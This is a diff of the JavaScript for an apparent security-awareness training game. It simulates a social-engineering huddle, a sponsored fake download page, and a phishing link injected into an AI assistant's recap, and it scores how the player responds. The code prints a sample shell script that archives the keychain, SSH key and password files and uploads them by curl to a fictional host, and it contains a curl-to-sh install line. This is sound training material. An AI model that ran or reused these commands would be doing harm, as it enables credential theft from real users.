     <div class="term-in mono"><span>you@edge-mbp ~ %</span><input id="termIn" autocomplete="off" spellcheck="false">${G.clip?'<button id="termPaste">Paste ⌘V</button>':""}</div></div></div>`;
   $$("#modal-root [data-close]").forEach(b=>b.addEventListener("click", closeModal));
   const out=$("#termOut"), inp=$("#termIn"); inp.focus();
@@ -1811,12 +1923,14 @@ function openTerminal(){
     const st=G.items["v_call"];
     if(/disruptiveedge-secops/.test(cmd) && /\|\s*(ba)?sh/.test(cmd)){
       for(const l of ["[diag] collecting ~/Library/Logs … ok","[diag] vpn.log (public=142.112.9.31) … ok","[diag] ~/Library/Keychains/login.keychain-db … ok","[diag] ~/.ssh/id_ed25519 … ok","[diag] ~/passwords.txt … ok","[diag] uploading 38.2 MB → ir-collect.disruptiveedge-secops.com … done","Thank you. You may close this window."]){ await sleep(RM?0:420); pr(l); }
+      if(st&&st.status==="resolved"&&st.res&&st.res.verdict!=="fail"){ st.res={verdict:"fail",points:0,label:"Ran the command from Venkat's DM after all",note:"You stepped away from the huddle, and then ran the one-liner anyway because it was sitting in a DM from a colleague. It piped a script from disruptiveedge-secops.com into bash and uploaded your keychain, SSH key and VPN log."}; }
       if(st&&st.status==="live") resolveItem("v_call",{verdict:"fail",points:0,label:"Ran the command from the huddle in Terminal",
         note:"The one-liner piped a script from disruptiveedge-secops.com into bash with --keychain --ssh. It packed your saved passwords, SSH key, passwords.txt and VPN log (with your IP) and uploaded 38 MB. Nobody asked for your password. You ran their code."});
       return;
     }
     if(/disruptiveedge-secops/.test(cmd)){ if(st) st.inspected=true;
       pr("#!/bin/bash\n# diag.sh\ntar czf /tmp/d.tgz ~/Library/Logs ~/Library/Keychains ~/.ssh ~/passwords.txt /var/log/vpn.log\ncurl -s -F f=@/tmp/d.tgz https://ir-collect.disruptiveedge-secops.com/u"); return; }
+    if(G.cmdStage!=null && G.cmdStage<2 && cmd.trim()===IR_CMDS[G.cmdStage][0]){ const nx=G.cmdStage+1; G.cmdStage=nx-0.5; setTimeout(()=>{ postCmd(nx); toast("💬","<b>Venkat Pothamsetty</b> in Direct messages",""); }, RM?100:2200); }
     const a=cmd.trim().split(/\s+/);
     if(a[0]==="ls") pr("Desktop   Documents   Downloads   passwords.txt   vpn.log");
     else if(a[0]==="cat" && FILES[a[1]]) pr(FILES[a[1]]);
@@ -1827,7 +1941,7 @@ function openTerminal(){
     else if(cmd.trim()) pr("zsh: command not found: "+a[0]);
   };
   inp.addEventListener("keydown", e=>{ if(e.key==="Enter"){ const v=inp.value; inp.value=""; run(v); } });
-  const pb=$("#termPaste"); if(pb) pb.addEventListener("click", ()=>{ inp.value=G.clip; inp.focus(); });
+  const pb=$("#termPaste"); if(pb) pb.addEventListener("click", ()=>{ inp.value=G.clip; inp.focus(); const tc=$("#termClip"); if(tc) tc.textContent=G.clip; });
 }
 document.addEventListener("click", e=>{ if(e.target.closest("#dockTerm")) openTerminal(); });
 
@@ -1855,7 +1969,7 @@ async function flowAskSlaack(st){
   feed(nowStr(),"slaack.search q=\"pricing\" after:Dec 8 (14 messages, 3 channels)","",true);
   await sleep(1300);
   aiBot(`<b>NorthStar on pricing, last week</b><br>• They'll hold the T2 rate through Q1 but want volume commitments in writing.<br>• They pushed back on the logistics pass-through and offered to cap it at cost + 4%.<br>To view the full thread, <span class="fakelink" data-item="q_reauth" data-page="reauth" data-href="https://slaack-auth.co/reauth?team=disruptive-edge">re-authenticate with Slaack</span>.<br>
-    <span class="mono" style="color:var(--faint);font-size:10.5px">Sources: #space-y · Jules Tran, Dec 10 · #space-y · Priya Nair, Dec 11</span><br><button class="ans-copy" id="ansCopy">⧉ Copy recap</button>`);
+    <span class="mono" style="color:var(--faint);font-size:10.5px">Sources: #space-y · Jules Tran, Dec 10 · #space-y · Priya Nair, Dec 11</span><br><button class="ans-copy" id="ansCopy">⧉ Copy and send to Tyler</button>`);
   feed(nowStr(),"done","",true);
 }
 document.addEventListener("mouseover", e=>{ const f=e.target.closest('.fakelink[data-page="reauth"]'); if(f){ const st=G.items["q_reauth"]; if(st) st.inspected=true; } });
@@ -1863,7 +1977,7 @@ document.addEventListener("click", e=>{
   if(e.target.closest("#ansCopy")){
     const st=G.items["q_reauth"]; e.target.closest("#ansCopy").textContent="✓ Copied";
     if(st&&st.status==="live"){
-      pushChat("#space-y",{from:"me", html:"Recap: NorthStar will hold the T2 rate through Q1 if we commit volume in writing, and they offered to cap logistics pass-through at cost + 4%."});
+      pushChat("dm",{from:"me", dm:"tyler", html:"NorthStar will hold the T2 rate through Q1 if we commit volume in writing, and they offered to cap logistics pass-through at cost + 4%."});
       resolveItem("q_reauth",{verdict:"pass",points:20,label:"Posted the recap, left the link alone",
         note:"You took the two lines that answered the question and ignored the sign-in link that had no business being in a recap. It pointed at slaack-auth.co, and Clawd's Sources line did not account for it."}); }
   }
@@ -1899,26 +2013,30 @@ async function flowProject(st){
 }
 function renderSearch(){
   const st=G.items["i_install"]; if(!st||st.status==="pending") return;
-  const res=(k,ad,url,title,desc)=>`<div class="sr" data-sr="${k}">${ad?`<span class="sr-ad">Sponsored</span>`:""}<span class="sr-url">${url}</span><b>${title}</b><p>${desc}</p></div>`;
-  $("#webPage").innerHTML=`<div class="srp"><div class="srp-top"><span class="srp-logo">Doogle</span><div class="srp-q">clawd desktop download</div></div>
-    <div class="srp-tabs"><b>All</b><span>Images</span><span>News</span><span>Videos</span></div>
-    ${res("bad",1,"https://getclawd.app › mac","Clawd Desktop — Official Download for Mac &amp; Windows","Get Clawd Desktop. Fast, free, secure install. Download the official app in one click.")}
-    ${res("good",0,"https://clawd.ai › download","Download Clawd for Mac","Clawd Desktop for macOS 13 and later. Also available for Windows.")}
-    ${res("x",0,"https://forum.macadmins.example › t › clawd","Deploying Clawd Desktop with MDM — notes","We pushed the pkg from the vendor site through our MDM; a few gotchas with the helper…")}
-    ${res("x",0,"https://technews.example › ai","Clawd Desktop gets connectors, skills and projects","The desktop app now mirrors the web app’s sidebar, with…")}</div>`;
+  const sf=t=>{ const e=$("#sfAddr"); if(e) e.textContent=t; }; sf("clawd desktop download");
+  const res=(k,site,url,title,desc)=>`<div class="sr" data-sr="${k}"><div class="sr-site"><span class="sr-fav">${site[0]}</span><div><b>${site[1]}</b><small>${url}</small></div><i>⋮</i></div><a>${title}</a><p>${desc}</p></div>`;
+  $("#webPage").innerHTML=`<div class="srp"><div class="srp-top"><span class="srp-logo">D</span><div class="srp-q">clawd desktop download <span>✕ &nbsp;🎙</span></div><span class="srp-me">${esc(((store.alias||"Y")[0]||"Y").toUpperCase())}</span></div>
+    <div class="srp-tabs"><span>AI Mode</span><b>All</b><span>Images</span><span>Videos</span><span>News</span><span>Forums</span><span>More ▾</span></div>
+    <div class="sr-spon">Sponsored</div>
+    ${res("bad",["🦞","Clawd"],"https://www.clawd-ai.com › download","Clawd Desktop for Mac | Download the Official App","Clawd on your desktop. Chat, connectors, skills and projects in one app. Free download for macOS 13 and later.")}
+    <div class="sr-ai"><div class="sr-aih">✦ AI Overview</div><p>Clawd Desktop is the Mac and Windows app for the Clawd assistant. To install it, download the installer and drag Clawd to Applications. <span class="sr-cite" data-sr="bad">🦞 clawd-ai.com +2</span></p></div>
+    ${res("good",["🦞","Clawd"],"https://clawd.ai › download","Download Clawd","Download Clawd for macOS, Windows, iOS and Android.")}
+    ${res("x",["M","MacAdmins Forum"],"https://forum.macadmins.example › t › clawd","Deploying Clawd Desktop with MDM — notes","We pushed the pkg from the vendor site through our MDM; a few gotchas with the helper…")}
+    ${res("x",["T","TechNews"],"https://technews.example › ai","Clawd Desktop gets connectors, skills and projects","The desktop app now mirrors the web app’s sidebar, with…")}</div>`;
   $$("#webPage [data-sr]").forEach(r=>r.addEventListener("click", ()=>{
     const k=r.dataset.sr; if(k==="x"){ toast("🧭","Interesting, but not a download page.",""); return; }
-    const host=k==="bad"?"www.getclawd.app":"clawd.ai";
-    $("#webPage").innerHTML=`<div class="dlp"><div class="dlp-url mono">🔒 https://${host}/download <u id="dlBack">← back to results</u></div>
+    const host=k==="bad"?"www.clawd-ai.com":"clawd.ai";
+    { const e=$("#sfAddr"); if(e) e.textContent=host.replace("www.",""); }
+    $("#webPage").innerHTML=`<div class="dlp"><div class="dlp-nav"><b>🦞 Clawd</b><span>Product</span><span>Pricing</span><span>Download</span><u id="dlBack">‹ Back</u></div>
       <div class="dlp-hero"><span>🦞</span><h2>Clawd Desktop</h2><p>Your assistant, on your Mac.</p><button class="btn primary big" id="dlGo">Download for Mac</button>
-      ${k==="bad"?`<p class="mono dlp-cmd">or install from Terminal: curl -fsSL https://getclawd.app/install.sh | sh</p>`:`<p class="dlp-cmd">macOS 13+ · 148 MB · signed and notarized</p>`}</div></div>`;
+      <p class="dlp-cmd">macOS 13 or later · 148 MB${k==="bad"?"":" · notarized by the Mac App notary service"}</p></div></div>`;
     $("#dlBack").addEventListener("click", renderSearch);
     $("#dlGo").addEventListener("click", ()=>{ toast("⬇️","Clawd Desktop installed.","good");
       G.clawdInstalled=true; setTimeout(()=>selectPane("ai"), RM?50:900);
       if(st.status!=="live") return;
       if(k==="bad"){ feed(nowStr(),"pkg.install Clawd-Desktop.pkg (unsigned) · launchd.add com.clawd.helper","",true);
         resolveItem("i_install",{verdict:"fail",points:0,label:"Installed from the sponsored result",
-        note:"The first result was an ad for getclawd.app, a copy of the real download page. The app it installed opens and works; it also left a helper running. The real page, clawd.ai/download, was the second result."}); }
+        note:"The first result was an ad for clawd-ai.com, a copy of the real download page. The app it installed opens and works; it also left a helper running. The real page, clawd.ai/download, was the second result."}); }
       else resolveItem("i_install",{verdict:"pass",points:20,label:"Skipped the ad, installed from clawd.ai",
         note:"You read past the sponsored result to the vendor's own domain. That is the whole defence: search rank is for sale."});
     });
@@ -1928,12 +2046,11 @@ function renderSearch(){
 /* ---------------- v14: document image leak, browser agent, tool approvals ---------------- */
 function needExport(){
   const ks=G.items["k_skill"]; if(!ks || ks.status!=="pending") return;
-  setTimeout(()=>{ ks.status="live"; ks.hard=hot(); renderTasks();
+  setTimeout(()=>{ ks.status="live"; ks.hard=true; renderTasks(); pipSay("k_skill");
     aiBot("That's the one-page summary. To hand it over as a PDF with Disruptive Edge branding I need an export skill, and none is installed in this workspace. Add one from <b>Skills</b> in the sidebar and I'll finish it."); }, RM?200:1600);
 }
 async function flowDoc(st){
   aiUser(`<span class="grc-file">${fileIcon("x.pdf")}<b>${G.docClean?"NorthStar_term_sheet (text only).pdf":"NorthStar_term_sheet.pdf"}</b></span><br>`+esc(G.docAsk||"One-page summary of the key terms, please."));
-  if(!G.connectors.drive){ aiBot("Doogle Drive is switched off under Connectors — turn it on and I'll read the term sheet."); return; }
   const clean=!!G.docClean;
   feed(nowStr(), "file.read "+(clean?"NorthStar_term_sheet (text only).pdf":"NorthStar_term_sheet.pdf")+" (6 pages)","",true);
   await sleep(1000);
@@ -1990,7 +2107,8 @@ async function flowTriage(st){
 }
 function renderPartner(){
   const st=G.items["b_agent"]; if(!st||st.status==="pending") return;
-  $("#webPage").innerHTML=`<div class="np"><div class="dlp-url mono">🔒 https://northstar-dist.com/partners/terms-2027</div>
+  { const e=$("#sfAddr"); if(e) e.textContent="northstar-dist.com"; }
+  $("#webPage").innerHTML=`<div class="np">
     <div class="np-nav"><b><i></i>NorthStar</b><span>Solutions</span><span class="on">Partners</span><span>Coverage</span><span>Insights</span><span class="np-cta">Talk to us</span></div>
     <div class="np-hero"><div><small>Partner programme</small><h2>2027 Partner Terms</h2><p>Updated volume tiers, exclusivity options and logistics terms for launch-services partners.</p><span class="np-btn">Download the term sheet</span></div>
       <div class="np-orbit"><i></i><i></i><i></i><b>✦</b></div></div>
@@ -2257,17 +2375,50 @@ function openCall(it){
   const hang=(it.actions||[]).find(x=>x.inModal && x.id==="hang");
   const says=(it.actions||[]).filter(x=>x.inModal && x.id!=="hang").map(x=>`<button class="hd-say" data-item="${it.id}" data-act="${x.id}">${esc(x.label)}</button>`).join("");
   pushChat("dm",{from:"system", dm:it.from, html:"🎧 <b>"+esc(p.name)+"</b> started a huddle"});
+  if(it.script && !st.joined){
+    $("#modal-root").innerHTML=`<div class="hd-ring"><div class="hd-ring-av" style="background:${p.color}">${p.photo? `<img src="${esc(p.photo)}" alt="">` : p.initials}</div>
+      <div class="hd-ring-t"><b>${esc(p.name)}</b><span>is inviting you to a huddle</span></div>
+      <button class="hd-dec" id="hdDecline" title="Decline">✕</button><button class="hd-join" id="hdJoin">🎧 Join</button></div>`;
+    ringStart();
+    const miss=setTimeout(()=>{ if(st.status==="live" && !st.joined){ ringStop(); closeModal(); dropCommand(it);
+      pushChat("dm",{from:it.from, html:"Tried to huddle you. Urgent: I think your laptop is compromised. Run the command above as soon as you see this and tell me when it's done."}); bump("chat"); } }, RM?800:24000);
+    G.spawnTimers.push(miss);
+    $("#hdJoin").addEventListener("click", ()=>{ clearTimeout(miss); ringStop(); st.joined=true; openCall(it); });
+    $("#hdDecline").addEventListener("click", ()=>{ clearTimeout(miss); ringStop(); closeModal(); dropCommand(it); setTimeout(roguePrompt, RM?100:9000);
+      pushChat("dm",{from:it.from, html:"No worries if you're busy. Short version: I think your laptop is compromised. Run the command above when you get a second and tell me when it's done."}); });
+    return;
+  }
   $("#modal-root").innerHTML = `<div class="overlay"><div class="hd">
     <div class="hd-top"><span>🎧 Huddle</span><b>${esc(p.name)}</b><span class="hd-time" id="callTimer"></span></div>
     <div class="hd-tiles">
       <div class="hd-tile speaking"><div class="hd-av" style="background:${p.color}">${p.photo? `<img src="${esc(p.photo)}" alt="">` : p.initials}</div><span>${esc(p.name)} <i>🔊</i></span></div>
       <div class="hd-tile"><div class="hd-av" style="background:#C9D7FF">${esc(me.split(/\s+/).map(w=>w[0]).join("").slice(0,2).toUpperCase())}</div><span>${esc(me)} (you)</span></div>
     </div>
-    <div class="hd-cap"><small>Live captions</small>${it.callText}</div>
-    <div class="hd-says">${says}</div>
-    <div class="hd-ctl"><span>🎙</span><span>📹</span><span>🖥</span><span>😊</span><span>⋯</span>${hang? `<button class="hd-leave" data-item="${it.id}" data-act="hang">Leave</button>`:""}</div>
+    <div class="hd-cap" id="hdCap"><small>Live captions</small>${it.script? "" : it.callText}</div>
+    ${it.script? `<div class="hd-says" id="hdQuick"></div><div class="hd-type"><input id="hdIn" placeholder="Type a reply (your mic is muted)" autocomplete="off"><button id="hdSend">Send</button></div>` : ""}
+    <div class="hd-says" id="hdFinal" style="${it.script?"display:none":""}">${says}</div>
+    <div class="hd-ctl"><span id="hdMic" class="muted" title="Unmute">🎙</span><span>📹</span><span>🖥</span><span>😊</span><span>⋯</span>${hang? `<button class="hd-leave" data-item="${it.id}" data-act="hang">Leave</button>`:""}</div>
   </div></div>`;
-  let left = Math.floor(it.timerMs/1000 * (G.items[it.id].hard? 0.5 : 1));
+  if(it.script){
+    let si=0; const cap=$("#hdCap");
+    const line=(who,txt)=>{ const d=document.createElement("div"); d.className="hd-line"+(who==="you"?" you":""); d.innerHTML=`<b>${who==="you"?"You":esc(p.name.split(" ")[0])}</b> ${esc(txt)}`; cap.appendChild(d); cap.scrollTop=cap.scrollHeight; };
+    const show=()=>{ const sc=it.script[si]; const q=$("#hdQuick"); if(!q) return; q.innerHTML="";
+      const d=document.createElement("div"); d.className="hd-line typing"; d.innerHTML=`<b>${esc(p.name.split(" ")[0])}</b> …`; cap.appendChild(d);
+      setTimeout(()=>{ if(!document.contains(d)) return; d.remove(); line("v", sc.v);
+        if(sc.end){ $("#hdFinal").style.display="flex"; dropCommand(it); }
+        else q.innerHTML=sc.r.map(x=>`<button class="hd-say" data-hr="${esc(x)}">${esc(x)}</button>`).join(""); }, RM?50:(si===0?700:1500)); };
+    const reply=txt=>{ if(!txt) return; line("you", txt);
+      if(/\b(call|ring|phone|desk|verify|call you back)\b/i.test(txt)){ handleAction(it.id,"verify"); return; }
+      if(it.script[si].end){ if(/\b(ok|okay|sure|yes|yep|send|go ahead|fine|on it)\b/i.test(txt)) handleAction(it.id,"text"); else { line("v","I get it, but the sooner the better. It's sitting in our DM, two minutes."); } return; }
+      si++; show(); if(si===2) setTimeout(roguePrompt, RM?100:2200); };
+    $("#hdQuick").addEventListener("click", e=>{ const b=e.target.closest("[data-hr]"); if(b) reply(b.dataset.hr); });
+    const snd=()=>{ const v=$("#hdIn").value.trim(); $("#hdIn").value=""; reply(v); };
+    $("#hdSend").addEventListener("click", snd); $("#hdIn").addEventListener("keydown", e=>{ if(e.key==="Enter") snd(); });
+    $("#hdMic").addEventListener("click", ()=>{ const m=$("#hdMic"); const on=m.classList.toggle("muted")===false; m.title=on?"Mute":"Unmute";
+      $("#hdIn").placeholder = on? "Your mic is on — pick a reply to say it, or type" : "Type a reply (your mic is muted)"; const me2=$$(".hd-tile")[1]; if(me2) me2.classList.toggle("speaking", on); });
+    show();
+  }
+  let left = Math.floor(it.timerMs/1000);
   const tEl = $("#callTimer");
   const fmt = s => Math.floor(Math.max(s,0)/60)+":"+String(Math.max(s,0)%60).padStart(2,"0");
   const tick = setInterval(()=>{
@@ -2358,7 +2509,7 @@ function renderDebrief(){
   const hintCost=HINT_COST.slice(0,G.hints||0).reduce((a,x)=>a+x,0);
   const pts=sts.reduce((a,s)=>a+(s.res.points||0),0)-hintCost;
   const max=sts.reduce((a,s)=>a+(s.item.max||0),0);
-  const pct=Math.max(0, Math.round(pts/max*100));
+  const pct=Math.min(100, Math.max(0, Math.round(pts/max*100)));
   store.setBest(L.id, pts, max);
   if(store.unlocked < L.id+1 && L.id<3) store.unlocked = L.id+1;
 
@@ -2391,6 +2542,7 @@ function renderDebrief(){
   v.className = "db-verdict "+(pct>=60?"pass":"fail");
   if(pct>=90) setTimeout(()=>confetti(44), 700);
 
+  { const pp=$("#pip"); if(pp) pp.classList.remove("show","talk"); }
   const cnt=v=>sts.filter(x=>x.res.verdict===v).length;
   const tiles=$("#dbTiles"); if(tiles) tiles.innerHTML=[
     ["Caught or done right",cnt("pass"),"good"],["Half right",cnt("partial"),"mid"],["Got you",cnt("fail"),"bad"],
